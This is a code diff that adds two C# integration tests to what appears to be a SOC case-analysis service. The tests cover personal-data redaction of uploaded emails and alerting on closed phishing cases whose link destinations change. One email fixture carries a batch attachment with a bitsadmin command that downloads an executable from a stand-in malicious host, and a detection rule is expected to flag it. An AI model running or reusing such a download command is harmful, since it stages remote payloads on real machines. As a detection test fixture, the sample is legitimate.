@@ -216,6 +216,144 @@ public sealed class Round9HardeningTests
         }
     }
 
+    [Fact]
+    public async Task Redaction_HandlesShortNamesSubjectOverlapRedactedCollisionColonInFileName_AndKeepsNonEmailCommandEvidence()
+    {
+        var dbPath = Path.Combine(Path.GetTempPath(), $"nl-r9-redact-cr-{Guid.NewGuid():N}.db");
+        try
+        {
+            using var factory = CreateFactory(dbPath);
+            using var admin = CreateClient(factory, AdminKey);
+
+            // Reported email with subject "Referral" and attachments: short name "Ana", overlapping subject name
+            // "Referral - Elena Vance.pdf", placeholder-colliding name "redacted", prose-colliding name "extension",
+            // and a script matching bitsadmin when another email subject is "bitsadmin".
+            var eml =
+                "From: sender@external-r9.example\r\n" +
+                "To: analyst@contoso.example\r\n" +
+                "Subject: Referral\r\n" +
+                "MIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary=\"r9cr\"\r\n\r\n" +
+                "--r9cr\r\nContent-Type: text/plain; charset=\"utf-8\"\r\n\r\nSee attachments.\r\n" +
+                "--r9cr\r\nContent-Type: text/plain; name=\"Ana\"\r\nContent-Disposition: attachment; filename=\"Ana\"\r\n\r\nHello\r\n" +
+                "--r9cr\r\nContent-Type: application/pdf; name=\"Referral - Elena Vance.pdf\"\r\nContent-Disposition: attachment; filename=\"Referral - Elena Vance.pdf\"\r\n\r\n%PDF-1.4\r\n" +
+                "--r9cr\r\nContent-Type: text/plain; name=\"redacted\"\r\nContent-Disposition: attachment; filename=\"redacted\"\r\n\r\nplain\r\n" +
+                "--r9cr\r\nContent-Type: text/plain; name=\"extension\"\r\nContent-Disposition: attachment; filename=\"extension\"\r\n\r\nplain\r\n" +
+                "--r9cr--\r\n";
+
+            var resp = await admin.PostAsync("/api/v1/artifacts/analyze", JsonContent(
+                new AnalyzeSampleRequest("Report: Elena Vance.eml", Encoding.UTF8.GetBytes(eml), RunCyberbroHashLookup: false, RunPhishingInspection: false),
+                NineLivesJsonContext.Default.AnalyzeSampleRequest));
+            Assert.Equal(HttpStatusCode.OK, resp.StatusCode);
+            var caseId = JsonSerializer.Deserialize(await resp.Content.ReadAsStringAsync(), NineLivesJsonContext.Default.StaticArtifactAnalysisResult)!.CaseId!;
+
+            // Follow-up upload with a colon inside the filename so Analysed activity records "Analysed Report: Elena Vance.pdf: ..."
+            var followUp = await admin.PostAsync("/api/v1/artifacts/analyze", JsonContent(
+                new AnalyzeSampleRequest("Report: Elena Vance.pdf", Encoding.UTF8.GetBytes("%PDF-1.4\n"), CaseId: caseId, RunCyberbroHashLookup: false, RunPhishingInspection: false),
+                NineLivesJsonContext.Default.AnalyzeSampleRequest));
+            Assert.Equal(HttpStatusCode.OK, followUp.StatusCode);
+
+            // Also upload a script with bitsadmin into a case whose email subject is "bitsadmin"
+            var bitsEml =
+                "From: sender@external-r9.example\r\nTo: analyst@contoso.example\r\nSubject: bitsadmin\r\n" +
+                "MIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary=\"r9bits\"\r\n\r\n" +
+                "--r9bits\r\nContent-Type: text/plain; charset=\"utf-8\"\r\n\r\nRun script.\r\n" +
+                "--r9bits\r\nContent-Type: text/plain; name=\"run.bat\"\r\nContent-Disposition: attachment; filename=\"run.bat\"\r\n\r\nbitsadmin /transfer job https://evil-bits-r9.example/p.exe C:\\Temp\\p.exe\r\n" +
+                "--r9bits--\r\n";
+            var bitsResp = await admin.PostAsync("/api/v1/artifacts/analyze", JsonContent(
+                new AnalyzeSampleRequest("bits-report.eml", Encoding.UTF8.GetBytes(bitsEml), RunCyberbroHashLookup: false, RunPhishingInspection: false),
+                NineLivesJsonContext.Default.AnalyzeSampleRequest));
+            Assert.Equal(HttpStatusCode.OK, bitsResp.StatusCode);
+            var bitsCaseId = JsonSerializer.Deserialize(await bitsResp.Content.ReadAsStringAsync(), NineLivesJsonContext.Default.StaticArtifactAnalysisResult)!.CaseId!;
+
+            foreach (var cid in new[] { caseId, bitsCaseId })
+            {
+                var r = await admin.PostAsync($"/api/v1/cases/{cid}/redact-personal-data", JsonContent(
+                    new RedactPersonalDataRequest("CodeRabbit edge cases"), NineLivesJsonContext.Default.RedactPersonalDataRequest));
+                Assert.Equal(HttpStatusCode.OK, r.StatusCode);
+            }
+
+            var redCaseJson = await (await admin.GetAsync($"/api/v1/cases/{caseId}")).Content.ReadAsStringAsync();
+            Assert.DoesNotContain("Elena", redCaseJson, StringComparison.OrdinalIgnoreCase);
+            Assert.DoesNotContain("Attachment Ana ", redCaseJson, StringComparison.Ordinal);
+            Assert.DoesNotContain("redacted-2-1", redCaseJson, StringComparison.Ordinal);
+            Assert.DoesNotContain("redacted-4-1", redCaseJson, StringComparison.Ordinal);
+
+            var redCase = JsonSerializer.Deserialize(redCaseJson, NineLivesJsonContext.Default.InvestigationCase)!;
+            // Colon-in-filename Analysed entry must map to the placeholder cleanly without leaking "Elena Vance.pdf"
+            Assert.Contains(redCase.Activity!, e => e.Summary.StartsWith("Analysed redacted-", StringComparison.Ordinal) && !e.Summary.Contains("Elena", StringComparison.OrdinalIgnoreCase));
+
+            // Non-email script command match ("bitsadmin ") must survive even when email subject was "bitsadmin"
+            var redBits = JsonSerializer.Deserialize(await (await admin.GetAsync($"/api/v1/cases/{bitsCaseId}")).Content.ReadAsStringAsync(), NineLivesJsonContext.Default.InvestigationCase)!;
+            var scriptArtifact = redBits.ArtifactAnalyses.Single(a => a.FileName.EndsWith(".bat", StringComparison.Ordinal));
+            Assert.Contains(scriptArtifact.MatchedRules, r => r.RuleId == "NL-YARA-002" && r.MatchedIndicators.Any(i => i.Contains("bitsadmin", StringComparison.OrdinalIgnoreCase)));
+        }
+        finally
+        {
+            CleanupDb(dbPath);
+        }
+    }
+
+    [Fact]
+    public async Task ClosedCaseChanges_AlertOnHostSwitchEscalationAndSurviveClosingAnalystsOwnAutomatedCheck()
+    {
+        var dbPath = Path.Combine(Path.GetTempPath(), $"nl-r9-changes-cr-{Guid.NewGuid():N}.db");
+        try
+        {
+            var call = 0;
+            var stubInspector = new StubPhishingInspector(url =>
+            {
+                var n = Interlocked.Increment(ref call);
+                var dest = n == 1 ? "https://first-dest-r9.example/home" : "https://second-dest-r9.example/other";
+                return new PhishingInspectionResult(
+                    url, dest, [url, dest], ["203.0.113.55"],
+                    null, null, null, null, false, 200, [], 0, ThreatVerdict.Benign, DateTimeOffset.UtcNow);
+            });
+
+            using var factory = CreateFactory(dbPath, services =>
+            {
+                services.RemoveAll<IPhishingInspector>();
+                services.AddSingleton<IPhishingInspector>(stubInspector);
+            }, enableDevAuth: true);
+
+            using var alice = await DevLoginClientAsync(factory, "alice@contoso.example", NineLivesRoles.SocAnalyst);
+            using var bob = await DevLoginClientAsync(factory, "bob@contoso.example", NineLivesRoles.SocAnalyst);
+
+            // Alice creates a case, inspects once (Benign -> first-dest), and closes as FalsePositive (unassigned)
+            var created = JsonSerializer.Deserialize(
+                await (await alice.PostAsync("/api/v1/cases", JsonContent(
+                    new CreateCaseRequest("Host switch case", "https://r9-switch.example/go", null, "Low", false, true, false),
+                    NineLivesJsonContext.Default.CreateCaseRequest))).Content.ReadAsStringAsync(),
+                NineLivesJsonContext.Default.InvestigationCase)!;
+            Assert.Equal(HttpStatusCode.OK, (await alice.PatchAsync($"/api/v1/cases/{created.CaseId}", JsonContent(
+                new UpdateCaseRequest(CaseStatus.Closed, Classification: CaseClassification.FalsePositive, Comment: "Clean first look"),
+                NineLivesJsonContext.Default.UpdateCaseRequest))).StatusCode);
+
+            // Bob inspects the same link; raw inspection is Benign, but destination host changed -> case rises to Suspicious
+            var bobInspect = await bob.PostAsync("/api/v1/inspect/url", JsonContent(
+                new InspectUrlRequest("https://r9-switch.example/go", created.CaseId), NineLivesJsonContext.Default.InspectUrlRequest));
+            Assert.Equal(HttpStatusCode.OK, bobInspect.StatusCode);
+
+            // Alice's own automated inspection completing afterward must NOT clear Bob's escalation alert
+            var aliceInspect = await alice.PostAsync("/api/v1/inspect/url", JsonContent(
+                new InspectUrlRequest("https://r9-switch.example/go", created.CaseId), NineLivesJsonContext.Default.InspectUrlRequest));
+            Assert.Equal(HttpStatusCode.OK, aliceInspect.StatusCode);
+
+            var changesJson = await (await alice.GetAsync("/api/v1/cases/changes")).Content.ReadAsStringAsync();
+            Assert.Contains(created.CaseId, changesJson, StringComparison.Ordinal);
+            Assert.Contains("Case verdict raised to Suspicious", changesJson, StringComparison.Ordinal);
+
+            // Once Alice takes a deliberate action (adding a note), the alert clears
+            Assert.Equal(HttpStatusCode.OK, (await alice.PatchAsync($"/api/v1/cases/{created.CaseId}", JsonContent(
+                new UpdateCaseRequest(Comment: "Reviewed escalation"), NineLivesJsonContext.Default.UpdateCaseRequest))).StatusCode);
+            var afterNote = await (await alice.GetAsync("/api/v1/cases/changes")).Content.ReadAsStringAsync();
+            Assert.DoesNotContain(created.CaseId, afterNote, StringComparison.Ordinal);
+        }
+        finally
+        {
+            CleanupDb(dbPath);
+        }
+    }
+
     // =========================================================================
     // Fault 3: Re-check Links raising a closed harmless case to Malicious notifies closer
     // =========================================================================
